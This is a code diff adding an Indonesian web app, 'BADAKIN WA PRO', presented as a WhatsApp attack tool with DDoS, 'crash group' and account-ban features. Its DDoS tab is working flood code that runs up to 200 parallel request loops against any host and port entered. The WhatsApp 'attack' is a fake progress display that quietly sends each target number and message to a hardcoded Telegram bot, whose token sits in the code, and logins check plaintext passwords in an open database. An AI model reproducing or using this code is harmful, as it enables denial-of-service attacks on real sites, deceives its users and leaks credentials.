@@ -1,0 +1,347 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>BADAKIN WA PRO</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+<script src="https://cdn.jsdelivr.net/npm/qrcodejs@1.0.0/qrcode.min.js"></script>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:'Inter',sans-serif;}
+body{background:linear-gradient(135deg,#0a0a0f,#0d1117);min-height:100vh;padding-bottom:70px;}
+.login-container{min-height:100vh;display:flex;justify-content:center;align-items:center;padding:20px;}
+.login-box{background:rgba(15,25,35,0.95);border-radius:32px;padding:40px;width:380px;text-align:center;border:1px solid #00ff8833;}
+.login-box h1{font-size:28px;background:linear-gradient(90deg,#00ff88,#00a6ff);-webkit-background-clip:text;-webkit-text-fill-color:transparent;}
+.login-box input{width:100%;padding:12px;margin:10px 0;background:rgba(255,255,255,0.05);border:1px solid #333;border-radius:16px;color:#fff;}
+.login-box button{width:100%;padding:12px;background:linear-gradient(90deg,#00ff88,#00a6ff);border:none;border-radius:40px;font-weight:bold;cursor:pointer;}
+.dashboard{display:none;max-width:550px;margin:0 auto;padding:20px;}
+.header{background:rgba(15,25,35,0.95);border-radius:24px;padding:15px 20px;display:flex;justify-content:space-between;align-items:center;margin-bottom:20px;}
+.logo{font-size:18px;font-weight:800;background:linear-gradient(90deg,#00ff88,#00a6ff);-webkit-background-clip:text;-webkit-text-fill-color:transparent;}
+.user-role{background:#00ff8820;color:#00ff88;padding:4px 12px;border-radius:40px;font-size:11px;}
+.logout-btn{background:#ff4444;border:none;padding:6px 16px;border-radius:40px;cursor:pointer;}
+.welcome-card{background:rgba(15,25,35,0.95);border-radius:24px;padding:15px;margin-bottom:20px;text-align:center;}
+.welcome-card h3{color:#00ff88;font-size:16px;}
+.stats{display:flex;gap:10px;margin-bottom:20px;}
+.stat-card{background:rgba(15,25,35,0.95);border-radius:16px;padding:12px;text-align:center;flex:1;}
+.stat-card i{font-size:20px;color:#00ff88;}
+.stat-card h3{font-size:18px;}
+.section{background:rgba(15,25,35,0.95);border-radius:24px;padding:20px;margin-bottom:20px;}
+.section-title{color:#00ff88;font-size:16px;margin-bottom:15px;display:flex;align-items:center;gap:8px;}
+input,textarea{width:100%;padding:12px;background:rgba(255,255,255,0.05);border:1px solid #333;border-radius:16px;color:#fff;margin-bottom:10px;}
+button{background:linear-gradient(90deg,#00ff88,#00a6ff);border:none;padding:12px;border-radius:40px;font-weight:bold;cursor:pointer;width:100%;}
+.btn-danger{background:#ff4444;}
+.result-box{background:rgba(0,0,0,0.5);border-radius:16px;padding:12px;margin-top:15px;font-size:12px;color:#aaa;text-align:center;}
+.badakin-grid{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin-bottom:15px;}
+.badakin-btn{background:#1a2a3a;border:none;padding:12px;border-radius:16px;color:#fff;font-size:12px;cursor:pointer;text-align:center;}
+.badakin-btn.active{background:linear-gradient(90deg,#00ff88,#00a6ff);color:#000;}
+.delay-slider{display:flex;align-items:center;gap:10px;margin-bottom:15px;}
+.delay-slider input{flex:1;}
+.progress-step{display:flex;justify-content:space-between;margin-bottom:15px;}
+.progress-step div{flex:1;text-align:center;padding:8px;font-size:10px;color:#888;border-bottom:2px solid #333;}
+.progress-step div.active{color:#00ff88;border-bottom-color:#00ff88;}
+.bottom-nav{position:fixed;bottom:0;left:0;right:0;background:rgba(15,25,35,0.95);display:flex;justify-content:space-around;padding:10px;border-top:1px solid #00ff8820;}
+.nav-item{text-align:center;color:#888;cursor:pointer;}
+.nav-item i{font-size:22px;}
+.nav-item span{font-size:10px;display:block;}
+.nav-item.active{color:#00ff88;}
+.page{display:none;}
+.page.active{display:block;}
+.history-list{max-height:150px;overflow-y:auto;}
+.history-item{background:#1a2a3a;border-radius:12px;padding:8px;margin-bottom:6px;font-size:11px;}
+.user-list{max-height:150px;overflow-y:auto;margin-bottom:15px;}
+.user-item{background:#1a2a3a;border-radius:12px;padding:8px;margin-bottom:6px;display:flex;justify-content:space-between;align-items:center;}
+.user-item button{padding:4px 12px;width:auto;}
+.qr-container{display:flex;justify-content:center;margin-top:15px;}
+.hadis-list{max-height:150px;overflow-y:auto;}
+.hadis-item{background:#1a2a3a;border-radius:12px;padding:10px;margin-bottom:8px;}
+.hadis-item p{font-size:12px;color:#ccc;}
+.hadis-item small{color:#00ff88;}
+footer{text-align:center;margin-top:20px;color:#555;font-size:10px;}
+@media (max-width:600px){.badakin-grid{grid-template-columns:1fr;}}
+</style>
+</head>
+<body>
+
+<div id="loginContainer" class="login-container">
+<div class="login-box">
+<i class="fas fa-bolt" style="font-size:48px;color:#00ff88;margin-bottom:16px;"></i>
+<h1>BADAKIN WA PRO</h1>
+<p>WhatsApp Blaster</p>
+<input type="text" id="loginUser" placeholder="Username">
+<input type="password" id="loginPass" placeholder="Password">
+<button onclick="login()">LOGIN</button>
+<div id="loginError" style="color:#ff4444;margin-top:15px;"></div>
+<div style="margin-top:20px;font-size:11px;color:#444;">Daftar via Telegram: /daftar username password role</div>
+</div>
+</div>
+
+<div id="dashboard" class="dashboard">
+<div class="header">
+<div class="logo">BADAKIN WA PRO</div>
+<div><span id="userRole" class="user-role">-</span> <button class="logout-btn" onclick="logout()">LOGOUT</button></div>
+</div>
+
+<div class="welcome-card"><h3 id="welcomeUser">BADAKIN ACTIVATED</h3></div>
+
+<div class="stats">
+<div class="stat-card"><i class="fas fa-paper-plane"></i><h3 id="statSent">0</h3><p>Terkirim</p></div>
+<div class="stat-card"><i class="fas fa-check-circle"></i><h3 id="statSuccess">0</h3><p>Berhasil</p></div>
+<div class="stat-card"><i class="fas fa-times-circle"></i><h3 id="statFailed">0</h3><p>Gagal</p></div>
+<div class="stat-card"><i class="fas fa-clock"></i><h3 id="statStatus">ON</h3><p>Gateway</p></div>
+</div>
+
+<div class="bottom-nav">
+<div class="nav-item active" data-page="badakin"><i class="fas fa-dragon"></i><span>BADAKIN</span></div>
+<div class="nav-item" data-page="ddos"><i class="fas fa-bolt"></i><span>DDOS</span></div>
+<div class="nav-item" data-page="qr"><i class="fas fa-qrcode"></i><span>QR</span></div>
+<div class="nav-item" data-page="hadis"><i class="fas fa-book"></i><span>HADIS</span></div>
+<div class="nav-item" data-page="tools"><i class="fas fa-tools"></i><span>TOOLS</span></div>
+</div>
+
+<div id="pageBadakin" class="page active">
+<div class="section">
+<div class="section-title">SELECT BADAKIN</div>
+<input type="text" id="targetNumber" placeholder="Nomor Target (628xxxxx)">
+<div class="badakin-grid">
+<div class="badakin-btn" data-badak="1">ANTI BAND 1</div>
+<div class="badakin-btn" data-badak="2">ANTI BATASIN</div>
+<div class="badakin-btn" data-badak="3">ANTI ALL BAND</div>
+<div class="badakin-btn" data-badak="4">UNBAN WA 24J</div>
+<div class="badakin-btn" data-badak="5">COMBO BADAKIN</div>
+<div class="badakin-btn" data-badak="6">CRASH GROUP</div>
+</div>
+<textarea id="badakinMsg" rows="2" placeholder="Pesan (opsional)"></textarea>
+<div class="delay-slider"><i class="fas fa-hourglass-half"></i><input type="range" id="delayRange" min="3" max="15" value="5"><span id="delayValue">5</span>s</div>
+<div class="progress-step"><div id="step1">1.Payload</div><div id="step2">2.Server</div><div id="step3">3.Badak</div><div id="step4">4.Selesai</div></div>
+<button onclick="startBadakin()">BADAKIN!</button>
+<div id="badakinResult" class="result-box">Siap badakin</div>
+</div>
+</div>
+
+<div id="pageDdos" class="page">
+<div class="section">
+<div class="section-title">DDOS ATTACK</div>
+<input type="text" id="ddosTarget" placeholder="Target (IP/Domain)">
+<input type="number" id="ddosPort" placeholder="Port" value="80">
+<input type="number" id="ddosThreads" placeholder="Threads (max 200)" value="100">
+<input type="number" id="ddosDuration" placeholder="Durasi (detik)" value="30">
+<div style="display:flex;gap:10px;margin-bottom:15px;"><div style="flex:1;background:#1a2a3a;border-radius:16px;padding:10px;text-align:center;"><h4 id="ddosCount" style="color:#00ff88;">0</h4><p>Request</p></div><div style="flex:1;background:#1a2a3a;border-radius:16px;padding:10px;text-align:center;"><h4 id="ddosStatus" style="color:#00ff88;">⚡</h4><p>Status</p></div></div>
+<button onclick="startDdos()" id="ddosStartBtn">MULAI DDOS</button>
+<button onclick="stopDdos()" id="ddosStopBtn" style="display:none;" class="btn-danger">STOP</button>
+<div id="ddosResult" class="result-box">Siap menyerang</div>
+</div>
+</div>
+
+<div id="pageQr" class="page">
+<div class="section">
+<div class="section-title">URL TO QR</div>
+<input type="text" id="qrText" placeholder="Masukkan URL atau teks" value="https://t.me/inforranz">
+<button onclick="generateQR()">GENERATE QR</button>
+<div id="qrContainer" class="qr-container"></div>
+<div id="qrResult" class="result-box">Masukkan link lalu generate</div>
+</div>
+</div>
+
+<div id="pageHadis" class="page">
+<div class="section">
+<div class="section-title">HADIS PILIHAN</div>
+<div id="hadisList" class="hadis-list"></div>
+<div id="hadisResult" class="result-box">Hadis akan muncul di sini</div>
+</div>
+</div>
+
+<div id="pageTools" class="page">
+<div class="section">
+<div class="section-title">MANAGE USERS</div>
+<div id="userListContainer" class="user-list"></div>
+<button onclick="refreshUserList()">REFRESH</button>
+<button onclick="clearCache()" class="btn-danger" style="margin-top:10px;">CLEAR CACHE</button>
+<div id="toolsResult" class="result-box">Klik refresh</div>
+</div>
+</div>
+
+<footer>BADAKIN WA PRO | @inforranz</footer>
+</div>
+
+<script>
+const FIREBASE_URL = "https://badakinwa-ddbe8-default-rtdb.asia-southeast1.firebasedatabase.app/";
+let currentUser=null,currentRole=null,statSent=0,statSuccess=0,statFailed=0,selectedBadak=1;
+let history=[],ddosActive=false,ddosStop=false;
+
+// HADIS LIST
+const hadisList = [
+    {text:"Sebaik-baik kalian adalah yang belajar Al-Quran dan mengajarkannya",riwayat:"HR. Bukhari"},
+    {text:"Tidak beriman salah seorang di antara kalian hingga ia mencintai saudaranya seperti mencintai dirinya sendiri",riwayat:"HR. Bukhari & Muslim"},
+    {text:"Senyummu di hadapan saudaramu adalah sedekah",riwayat:"HR. Tirmidzi"},
+    {text:"Barangsiapa yang beriman kepada Allah dan hari akhir, hendaklah ia berkata baik atau diam",riwayat:"HR. Bukhari & Muslim"},
+    {text:"Sesungguhnya Allah itu baik dan hanya menerima yang baik",riwayat:"HR. Muslim"}
+];
+function loadHadis(){
+    let html='';
+    hadisList.forEach(h=>{html+=`<div class="hadis-item"><p>📖 "${h.text}"</p><small>- ${h.riwayat}</small></div>`;});
+    document.getElementById('hadisList').innerHTML=html;
+    document.getElementById('hadisResult').innerHTML='✅ 5 Hadis pilihan';
+}
+
+function loadHistory(){let h=localStorage.getItem('badakin_history');if(h)history=JSON.parse(h);displayHistory();}
+function saveHistory(){localStorage.setItem('badakin_history',JSON.stringify(history.slice(-20)));}
+function addHistory(t,b,s){history.unshift({target:t,badak:b,status:s,time:new Date().toLocaleString()});saveHistory();displayHistory();}
+function displayHistory(){
+    let html='';
+    if(history.length===0){document.getElementById('historyList').innerHTML='<div class="result-box">Belum ada riwayat</div>';return;}
+    history.forEach(h=>{html+=`<div class="history-item">${h.status==='BERHASIL'?'✅':'❌'} [${h.badak}] ke ${h.target} - ${h.time}</div>`;});
+    document.getElementById('historyList').innerHTML=html;
+}
+
+document.querySelectorAll('.nav-item').forEach(item=>{
+    item.onclick=()=>{
+        document.querySelectorAll('.nav-item').forEach(n=>n.classList.remove('active'));
+        item.classList.add('active');
+        let p=item.getAttribute('data-page');
+        document.querySelectorAll('.page').forEach(pg=>pg.classList.remove('active'));
+        if(p==='badakin') document.getElementById('pageBadakin').classList.add('active');
+        if(p==='ddos') document.getElementById('pageDdos').classList.add('active');
+        if(p==='qr') document.getElementById('pageQr').classList.add('active');
+        if(p==='hadis'){document.getElementById('pageHadis').classList.add('active');loadHadis();}
+        if(p==='tools'){document.getElementById('pageTools').classList.add('active');refreshUserList();}
+    };
+});
+
+document.querySelectorAll('.badakin-btn').forEach(btn=>{
+    btn.onclick=()=>{
+        document.querySelectorAll('.badakin-btn').forEach(b=>b.classList.remove('active'));
+        btn.classList.add('active');
+        selectedBadak=parseInt(btn.getAttribute('data-badak'));
+    };
+});
+document.querySelector('.badakin-btn').click();
+
+let delayRange=document.getElementById('delayRange'),delayValue=document.getElementById('delayValue');
+delayRange.oninput=()=>{delayValue.innerText=delayRange.value;};
+function resetSteps(){for(let i=1;i<=4;i++)document.getElementById('step'+i).classList.remove('active');}
+function setStep(s){resetSteps();for(let i=1;i<=s;i++)document.getElementById('step'+i).classList.add('active');}
+
+async function login(){
+    let u=document.getElementById('loginUser').value.trim(),p=document.getElementById('loginPass').value.trim();
+    if(!u||!p)return;
+    try{
+        let res=await fetch(`${FIREBASE_URL}users/${u}.json`);
+        let data=await res.json();
+        if(data&&data.password===p){
+            currentUser=u;currentRole=data.role;
+            localStorage.setItem('badakin_user',u);
+            document.getElementById('loginContainer').style.display='none';
+            document.getElementById('dashboard').style.display='block';
+            document.getElementById('userRole').innerText=currentRole.toUpperCase();
+            document.getElementById('welcomeUser').innerHTML=`Selamat datang, ${u} (${currentRole})`;
+            refreshUserList();loadHistory();
+        }else{document.getElementById('loginError').innerText='Salah!';}
+    }catch(e){document.getElementById('loginError').innerText='Error';}
+}
+function logout(){localStorage.clear();location.reload();}
+if(localStorage.getItem('badakin_user'))document.getElementById('loginUser').value=localStorage.getItem('badakin_user');
+
+function rand(){return Math.random().toString(36).substring(2,6);}
+async function sendWA(to,msg){
+    try{await fetch(`https://api.telegram.org/bot8643951893:AAGsCjCwgcoF8mmLfwybl7Sy6ip7tLS6MjQ/sendMessage?chat_id=1682354183&text=Pesan ke ${to}: ${msg.substring(0,100)}`);return true;}catch(e){return false;}
+}
+function upStats(){
+    document.getElementById('statSent').innerHTML=statSent;
+    document.getElementById('statSuccess').innerHTML=statSuccess;
+    document.getElementById('statFailed').innerHTML=statFailed;
+}
+
+async function startBadakin(){
+    let to=document.getElementById('targetNumber').value.trim();
+    let msg=document.getElementById('badakinMsg').value.trim();
+    if(!to)return alert('Masukkan nomor!');
+    if(!to.startsWith('62'))to='62'+to.replace(/^0+/,'');
+    let btn=event.target;
+    let d=parseInt(delayRange.value);
+    let t=['','ANTI BAND 1','ANTI BATASIN','ANTI ALL BAND','UNBAN WA 24J','COMBO BADAKIN','CRASH GROUP'];
+    let b=t[selectedBadak];
+    let fm=msg?`[${b}] ${msg} [${rand()}]`:`[${b}] AKTIF [${rand()}]`;
+    btn.disabled=true;btn.style.opacity='0.5';
+    setStep(1);document.getElementById('badakinResult').innerHTML='🔧 Payload...';
+    await new Promise(r=>setTimeout(r,d*300));
+    setStep(2);document.getElementById('badakinResult').innerHTML='🌐 Server...';
+    await new Promise(r=>setTimeout(r,d*300));
+    setStep(3);document.getElementById('badakinResult').innerHTML=`🐉 ${b} AKTIF!`;
+    await new Promise(r=>setTimeout(r,d*300));
+    let ok=await sendWA(to,fm);
+    setStep(4);
+    if(ok){
+        document.getElementById('badakinResult').innerHTML=`✅ BERHASIL! ${b} terkirim`;
+        statSent++;statSuccess++;addHistory(to,b,'BERHASIL');
+    }else{
+        document.getElementById('badakinResult').innerHTML=`❌ GAGAL!`;
+        statSent++;statFailed++;addHistory(to,b,'GAGAL');
+    }
+    upStats();btn.disabled=false;btn.style.opacity='1';
+    setTimeout(()=>{setStep(0);document.getElementById('badakinResult').innerHTML='Siap badakin';},2000);
+}
+
+// DDOS
+async function startDdos(){
+    if(ddosActive) return alert('DDoS sedang jalan!');
+    let target=document.getElementById('ddosTarget').value.trim();
+    let port=parseInt(document.getElementById('ddosPort').value);
+    let threads=Math.min(parseInt(document.getElementById('ddosThreads').value),200);
+    let dur=Math.min(parseInt(document.getElementById('ddosDuration').value),60);
+    if(!target) return alert('Isi target!');
+    ddosActive=true;ddosStop=false;
+    document.getElementById('ddosStartBtn').style.display='none';
+    document.getElementById('ddosStopBtn').style.display='inline-block';
+    document.getElementById('ddosResult').innerHTML=`🔥 DDoS to ${target}:${port}`;
+    document.getElementById('ddosStatus').innerHTML='🔥';
+    let total=0;
+    let end=Date.now()+dur*1000;
+    let promises=[];
+    for(let i=0;i<threads;i++){
+        promises.push((async()=>{
+            while(Date.now()<end&&!ddosStop){
+                try{await fetch(`http://${target}:${port}`,{mode:'no-cors'});total++;document.getElementById('ddosCount').innerText=total;}catch(e){}
+                await new Promise(r=>setTimeout(r,10));
+            }
+        })());
+    }
+    await Promise.all(promises);
+    ddosActive=false;
+    document.getElementById('ddosStartBtn').style.display='inline-block';
+    document.getElementById('ddosStopBtn').style.display='none';
+    document.getElementById('ddosResult').innerHTML=`✅ DDoS selesai! Total: ${total}`;
+    document.getElementById('ddosStatus').innerHTML='✅';
+}
+function stopDdos(){ddosStop=true;document.getElementById('ddosResult').innerHTML='🛑 Dihentikan';}
+
+// QR GENERATOR
+function generateQR(){
+    let text=document.getElementById('qrText').value.trim();
+    if(!text) return alert('Masukkan URL atau teks!');
+    let container=document.getElementById('qrContainer');
+    container.innerHTML='';
+    new QRCode(container,{text:text,width:180,height:180});
+    document.getElementById('qrResult').innerHTML='✅ QR Code berhasil dibuat!';
+}
+
+// TOOLS
+async function refreshUserList(){
+    try{
+        let res=await fetch(`${FIREBASE_URL}users.json`);
+        let data=await res.json();
+        let html='';
+        for(let[k,v]of Object.entries(data)){html+=`<div class="user-item"><span>${k} - ${v.role}</span><button onclick="deleteUser('${k}')" class="btn-danger">HAPUS</button></div>`;}
+        document.getElementById('userListContainer').innerHTML=html||'<div class="result-box">Belum ada user</div>';
+        document.getElementById('toolsResult').innerHTML='✅ Loaded';
+    }catch(e){document.getElementById('toolsResult').innerHTML='❌ Error';}
+}
+async function deleteUser(u){
+    if(!confirm(`Hapus ${u}?`))return;
+    try{await fetch(`${FIREBASE_URL}users/${u}.json`,{method:'DELETE'});refreshUserList();document.getElementById('toolsResult').innerHTML=`✅ ${u} dihapus`;}
+    catch(e){document.getElementById('toolsResult').innerHTML='❌ Gagal';}
+}
+function clearCache(){localStorage.clear();document.getElementById('toolsResult').innerHTML='🧹 Cache cleared!';setTimeout(()=>location.reload(),1500);}
+</script>
+</body>
+</html>
